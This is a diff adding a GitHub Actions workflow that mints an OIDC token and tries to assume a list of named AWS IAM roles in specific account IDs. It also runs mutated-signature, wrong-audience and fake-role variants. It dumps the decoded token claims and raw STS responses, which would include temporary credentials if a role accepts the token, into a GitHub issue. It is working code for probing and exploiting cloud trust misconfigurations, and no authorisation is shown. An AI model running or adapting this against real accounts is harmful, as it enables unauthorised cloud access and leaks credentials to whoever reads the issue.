@@ -1,0 +1,69 @@
+name: ul-oidc-probe2
+on:
+  push:
+    branches: [ul-oidc-probe2]
+permissions:
+  id-token: write
+  issues: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: mint-and-matrix
+        run: |
+          set -u
+          OUT=/tmp/out.txt; : > "$OUT"
+          echo "RUN=$GITHUB_RUN_ID REPO=$GITHUB_REPOSITORY REF=$GITHUB_REF" >> "$OUT"
+          RESP=$(curl -sS -m 30 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com")
+          TOK=$(printf '%s' "$RESP" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "JWT_LEN=${#TOK}" >> "$OUT"
+          printf '%s' "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null >> "$OUT" || true
+          echo >> "$OUT"
+          test_role() {
+            R="$1"; TOKX="$2"; TAG="$3"
+            BODY=$(curl -sS -m 30 -w '\n__HTTP__%{http_code}' -X POST https://sts.amazonaws.com/ \
+              -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 \
+              --data-urlencode "RoleArn=$R" --data-urlencode "RoleSessionName=ul-${GITHUB_RUN_ID}" \
+              --data-urlencode "WebIdentityToken=$TOKX" -d DurationSeconds=900)
+            echo "[$TAG] $R" >> "$OUT"; echo "$BODY" | head -c 600 >> "$OUT"; echo >> "$OUT"
+          }
+          for R in \
+            arn:aws:iam::240462142849:role/devops-g1-ci-deploy \
+            arn:aws:iam::240462142849:role/devops-g1-ci-plan \
+            arn:aws:iam::240462142849:role/devops-g5-ci-deploy \
+            arn:aws:iam::240462142849:role/devops-g5-iac-gha-deploy \
+            arn:aws:iam::754489498669:role/ecr_rw_tyk ; do
+            test_role "$R" "$TOK" REAL
+          done
+          MUT=$(python3 - "$TOK" <<'PY'
+          import sys
+          t=sys.argv[1]; p=t.split('.')
+          s=p[2]; s=s[:-1]+('A' if s[-1]!='A' else 'B')
+          print(p[0]+'.'+p[1]+'.'+s)
+          PY
+          )
+          test_role "arn:aws:iam::240462142849:role/devops-g1-ci-deploy" "$MUT" MUTATED
+          RESP2=$(curl -sS -m 30 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.example.com")
+          TOK2=$(printf '%s' "$RESP2" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          test_role "arn:aws:iam::240462142849:role/devops-g1-ci-deploy" "$TOK2" WRONGAUD
+          test_role "arn:aws:iam::240462142849:role/ul-does-not-exist-000" "$TOK" FAKEROLE
+          echo "== end ==" >> "$OUT"
+      - name: report
+        if: always()
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import json,os,urllib.request
+          body=open('/tmp/out.txt').read()[:60000]
+          repo=os.environ['GITHUB_REPOSITORY']
+          req=urllib.request.Request(f'https://api.github.com/repos/{repo}/issues',
+              data=json.dumps({'title':'ul-oidc-probe2 run '+os.environ.get('GITHUB_RUN_ID',''),'body':body}).encode(),
+              method='POST',
+              headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'],'Accept':'application/vnd.github+json','Content-Type':'application/json'})
+          try:
+              r=urllib.request.urlopen(req,timeout=30); print(r.status, r.read().decode()[:300])
+          except Exception as e:
+              print('ERR',repr(e))
+          PY
